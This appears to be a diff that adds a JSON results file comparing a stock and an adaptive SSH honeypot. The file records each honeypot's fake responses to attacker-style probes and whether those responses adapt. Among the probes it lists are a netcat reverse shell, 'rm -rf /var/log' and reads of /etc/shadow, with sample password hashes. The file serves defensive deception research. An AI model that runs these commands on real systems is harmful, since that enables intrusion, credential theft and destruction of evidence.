@@ -1,0 +1,193 @@
+{
+  "generated_at": "2026-10-10T20:18:20+00:00",
+  "stock": {
+    "available": true,
+    "port": 2223,
+    "repertoire": [
+      {
+        "command": "whoami",
+        "response": "root"
+      },
+      {
+        "command": "id",
+        "response": "uid=0(root) gid=0(root) groups=0(root)"
+      },
+      {
+        "command": "uname -a",
+        "response": "Linux web-01 6.1.0-21-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.90-1 (2024-05-03) x86_64 GNU/Linux"
+      },
+      {
+        "command": "ls -la",
+        "response": "drwx------ 1 root root 4096 2024-06-12 00:00 .\ndrwxr-xr-x 1 root root    0 2024-06-12 00:00 ..\n-rw-r--r-- 1 root root  571 2021-04-10 20:00 .bashrc\n-rw-r--r-- 1 root root  161 2019-07-09 10:05 .profile"
+      },
+      {
+        "command": "cat /etc/passwd",
+        "response": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/bin/sh\nbin:x:2:2:bin:/bin:/bin/sh\nsys:x:3:3:sys:/dev:/bin/sh\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/bin/sh\nman:x:6:12:man:/var/cache/man:/bin/sh\nlp:x:7:7:lp:/var/spool/lpd:/bin/sh\nmail:x:8:8:mail:/var/mail:/bin/sh\nnews:x:9:9:news:/var/spool/news:/bin/sh\nuucp:x:10:10:uucp:/var/spool/uucp:/bin/sh\nproxy:x:13:13:proxy:/bin:/bin/sh\nwww-data:x:33:33:www-data:/var/www:/bin/sh\nbackup:x:34:34:backup:/var/backups:/bin/sh\nlist:x:38:38:Mailing List Manager:/var/list:/bin/sh\nirc:x:39:39:ircd:/var/run/ircd:/bin/sh\ngnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh\nnobody:x:65534:65534:nobody:/nonexistent:/bin/sh\nlibuuid:x:100:101::/var/lib/libuuid:/bin/sh\nsshd:x:101:65534::/var/run/sshd:/usr/sbin/nologin\nphil:x:1000:1000:Phil California,,,:/home/phil:/bin/bash"
+      },
+      {
+        "command": "cat /etc/shadow",
+        "response": "root:$6$4aOmWdpJ$/kyPOik9rR0kSLyABIYNXgg/UqlWX3c1eIaovOLWphShTGXmuUAMq6iu9DrcQqlVUw3Pirizns4u27w3Ugvb6.:15800:0:99999:7:::\ndaemon:*:15800:0:99999:7:::\nbin:*:15800:0:99999:7:::\nsys:*:15800:0:99999:7:::\nsync:*:15800:0:99999:7:::\ngames:*:15800:0:99999:7:::\nman:*:15800:0:99999:7:::\nlp:*:15800:0:99999:7:::\nmail:*:15800:0:99999:7:::\nnews:*:15800:0:99999:7:::\nuucp:*:15800:0:99999:7:::\nproxy:*:15800:0:99999:7:::\nwww-data:*:15800:0:99999:7:::\nbackup:*:15800:0:99999:7:::\nlist:*:15800:0:99999:7:::\nirc:*:15800:0:99999:7:::\ngnats:*:15800:0:99999:7:::\nnobody:*:15800:0:99999:7:::\nlibuuid:!:15800:0:99999:7:::\nsshd:*:15800:0:99999:7:::\nphil:$6$ErqInBoz$FibX212AFnHMvyZdWW87bq5Cm3214CoffqFuUyzz.ZKmZ725zKqSPRRlQ1fGGP02V/WawQWQrDda6YiKERNR61:15800:0:99999:7:::"
+      },
+      {
+        "command": "sudo -l",
+        "response": "sudo: illegal option -- l\nsudo: Only one of the -e, -h, -i, -K, -l, -s, -v or -V options may be specified\nusage: sudo [-D level] -h | -K | -k | -V\nusage: sudo -v [-AknS] [-D level] [-g groupname|#gid] [-p prompt] [-u user name|#uid]\nusage: sudo -l[l] [-AknS] [-D level] [-g groupname|#gid] [-p prompt] [-U user name] [-u user name|#uid] [-g groupname|#gid] [command]\nusage: sudo [-AbEHknPS] [-r role] [-t type] [-C fd] [-D level] [-g groupname|#gid] [-p prompt] [-u user name|#uid] [-g groupname|#gid] [VAR=value] [-i|-s] [<command>]\nusage: sudo -e [-AknS] [-r role] [-t type] [-C fd] [-D level] [-g groupname|#gid] [-p prompt] [-u user name|#uid] file ..."
+      },
+      {
+        "command": "ps aux",
+        "response": ""
+      },
+      {
+        "command": "ip route",
+        "response": "-bash: ip: command not found"
+      },
+      {
+        "command": "systemctl status backup-agent",
+        "response": "-bash: systemctl: command not found"
+      },
+      {
+        "command": "cat /root/internal_hosts.txt",
+        "response": "cat: /root/internal_hosts.txt: No such file or directory"
+      },
+      {
+        "command": "nc -e /bin/sh 10.0.4.8 4444",
+        "response": "nc: invalid option -- 'e'\nusage: nc [-46CDdFhklNnrStUuvZz] [-I length] [-i interval] [-M ttl]\n\t  [-m minttl] [-O length] [-P proxy_username] [-p source_port]\n\t  [-q seconds] [-s source] [-T keyword] [-V rtable] [-W recvlimit] [-w timeout]\n\t  [-X proxy_protocol] [-x proxy_address[:port]]\t\t  [destination] [port]"
+      },
+      {
+        "command": "rm -rf /var/log",
+        "response": ""
+      }
+    ],
+    "adaptation": [
+      {
+        "case": "credential access",
+        "probe": "cat /etc/shadow",
+        "cold": "root:$6$4aOmWdpJ$/kyPOik9rR0kSLyABIYNXgg/UqlWX3c1eIaovOLWphShTGXmuUAMq6iu9DrcQqlVUw3Pirizns4u27w3Ugvb6.:15800:0:99999:7:::\ndaemon:*:15800:0:99999:7:::\nbin:*:15800:0:99999:7:::\nsys:*:15800:0:99999:7:::\nsync:*:15800:0:99999:7:::\ngames:*:15800:0:99999:7:::\nman:*:15800:0:99999:7:::\nlp:*:15800:0:99999:7:::\nmail:*:15800:0:99999:7:::\nnews:*:15800:0:99999:7:::\nuucp:*:15800:0:99999:7:::\nproxy:*:15800:0:99999:7:::\nwww-data:*:15800:0:99999:7:::\nbackup:*:15800:0:99999:7:::\nlist:*:15800:0:99999:7:::\nirc:*:15800:0:99999:7:::\ngnats:*:15800:0:99999:7:::\nnobody:*:15800:0:99999:7:::\nlibuuid:!:15800:0:99999:7:::\nsshd:*:15800:0:99999:7:::\nphil:$6$ErqInBoz$FibX212AFnHMvyZdWW87bq5Cm3214CoffqFuUyzz.ZKmZ725zKqSPRRlQ1fGGP02V/WawQWQrDda6YiKERNR61:15800:0:99999:7:::",
+        "primed": "root:$6$4aOmWdpJ$/kyPOik9rR0kSLyABIYNXgg/UqlWX3c1eIaovOLWphShTGXmuUAMq6iu9DrcQqlVUw3Pirizns4u27w3Ugvb6.:15800:0:99999:7:::\ndaemon:*:15800:0:99999:7:::\nbin:*:15800:0:99999:7:::\nsys:*:15800:0:99999:7:::\nsync:*:15800:0:99999:7:::\ngames:*:15800:0:99999:7:::\nman:*:15800:0:99999:7:::\nlp:*:15800:0:99999:7:::\nmail:*:15800:0:99999:7:::\nnews:*:15800:0:99999:7:::\nuucp:*:15800:0:99999:7:::\nproxy:*:15800:0:99999:7:::\nwww-data:*:15800:0:99999:7:::\nbackup:*:15800:0:99999:7:::\nlist:*:15800:0:99999:7:::\nirc:*:15800:0:99999:7:::\ngnats:*:15800:0:99999:7:::\nnobody:*:15800:0:99999:7:::\nlibuuid:!:15800:0:99999:7:::\nsshd:*:15800:0:99999:7:::\nphil:$6$ErqInBoz$FibX212AFnHMvyZdWW87bq5Cm3214CoffqFuUyzz.ZKmZ725zKqSPRRlQ1fGGP02V/WawQWQrDda6YiKERNR61:15800:0:99999:7:::",
+        "adapted": false
+      },
+      {
+        "case": "network path",
+        "probe": "ip route",
+        "cold": "-bash: ip: command not found",
+        "primed": "-bash: ip: command not found",
+        "adapted": false
+      },
+      {
+        "case": "persistence hook",
+        "probe": "systemctl status backup-agent",
+        "cold": "-bash: systemctl: command not found",
+        "primed": "-bash: systemctl: command not found",
+        "adapted": false
+      },
+      {
+        "case": "lateral movement",
+        "probe": "cat /root/internal_hosts.txt",
+        "cold": "cat: /root/internal_hosts.txt: No such file or directory",
+        "primed": "cat: /root/internal_hosts.txt: No such file or directory",
+        "adapted": false
+      },
+      {
+        "case": "discovery surface",
+        "probe": "ls -la",
+        "cold": "drwx------ 1 root root 4096 2024-06-12 00:00 .\ndrwxr-xr-x 1 root root    0 2024-06-12 00:00 ..\n-rw-r--r-- 1 root root  571 2021-04-10 20:00 .bashrc\n-rw-r--r-- 1 root root  161 2019-07-09 10:05 .profile",
+        "primed": "drwx------ 1 root root 4096 2024-06-12 00:00 .\ndrwxr-xr-x 1 root root    0 2024-06-12 00:00 ..\n-rw-r--r-- 1 root root  571 2021-04-10 20:00 .bashrc\n-rw-r--r-- 1 root root  161 2019-07-09 10:05 .profile",
+        "adapted": false
+      }
+    ]
+  },
+  "adaptive": {
+    "available": true,
+    "port": 2224,
+    "repertoire": [
+      {
+        "command": "whoami",
+        "response": "root"
+      },
+      {
+        "command": "id",
+        "response": "uid=0(root) gid=0(root) groups=0(root)"
+      },
+      {
+        "command": "uname -a",
+        "response": "Linux web-01 5.15.0-1031-azure #39-Ubuntu SMP x86_64 GNU/Linux"
+      },
+      {
+        "command": "ls -la",
+        "response": ".bashrc  .profile  services.txt  system-info.txt  users.txt"
+      },
+      {
+        "command": "cat /etc/passwd",
+        "response": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin"
+      },
+      {
+        "command": "cat /etc/shadow",
+        "response": "cat: /etc/shadow: Permission denied"
+      },
+      {
+        "command": "sudo -l",
+        "response": "User root may run the following commands on web-01:\n    (ALL) NOPASSWD: /usr/bin/systemctl status *"
+      },
+      {
+        "command": "ps aux",
+        "response": "PID TTY          TIME CMD\n  1 ?        00:00:01 init\n 82 pts/0    00:00:00 sshd\n211 ?        00:00:00 nginx"
+      },
+      {
+        "command": "ip route",
+        "response": "default via 10.0.0.1 dev eth0"
+      },
+      {
+        "command": "systemctl status backup-agent",
+        "response": "backup-agent.service - nightly backup agent\nLoaded: loaded (/etc/systemd/system/backup-agent.service; enabled)\nActive: active (running)"
+      },
+      {
+        "command": "cat /root/internal_hosts.txt",
+        "response": "10.0.4.8 fileserver\n10.0.4.12 db-staging"
+      },
+      {
+        "command": "nc -e /bin/sh 10.0.4.8 4444",
+        "response": "Connecting to 10.0.4.8...\nConnection established (simulated; no network traffic sent)."
+      },
+      {
+        "command": "rm -rf /var/log",
+        "response": "rm: operation recorded in simulated shell; no filesystem was changed"
+      }
+    ],
+    "adaptation": [
+      {
+        "case": "credential access",
+        "probe": "cat /etc/shadow",
+        "cold": "cat: /etc/shadow: Permission denied",
+        "primed": "root:$6$demo$synthetic-hash-not-usable:20000:0:99999:7:::\nbackup:$6$demo$synthetic-hash-not-usable:20000:0:99999:7:::\n# rotation: disabled by ops on 2026-09-14 (simulated)",
+        "adapted": true
+      },
+      {
+        "case": "network path",
+        "probe": "ip route",
+        "cold": "default via 10.0.0.1 dev eth0",
+        "primed": "default via 10.0.0.1 dev eth0\n10.0.4.0/24 via 10.0.0.1 dev eth0",
+        "adapted": true
+      },
+      {
+        "case": "persistence hook",
+        "probe": "systemctl status backup-agent",
+        "cold": "backup-agent.service - nightly backup agent\nLoaded: loaded (/etc/systemd/system/backup-agent.service; enabled)\nActive: active (running)",
+        "primed": "backup-agent.service - nightly backup agent\nLoaded: loaded (/etc/systemd/system/backup-agent.service; enabled)\nActive: active (running)",
+        "adapted": false
+      },
+      {
+        "case": "lateral movement",
+        "probe": "cat /root/internal_hosts.txt",
+        "cold": "10.0.4.8 fileserver\n10.0.4.12 db-staging",
+        "primed": "10.0.4.8 fileserver\n10.0.4.12 db-staging\n# 10.0.4.0/24 reachable via ops jump host (simulated)",
+        "adapted": true
+      },
+      {
+        "case": "discovery surface",
+        "probe": "ls -la",
+        "cold": ".bashrc  .profile  services.txt  system-info.txt  users.txt",
+        "primed": ".bashrc  .profile  services.txt  system-info.txt  users.txt",
+        "adapted": false
+      }
+    ]
+  }
+}
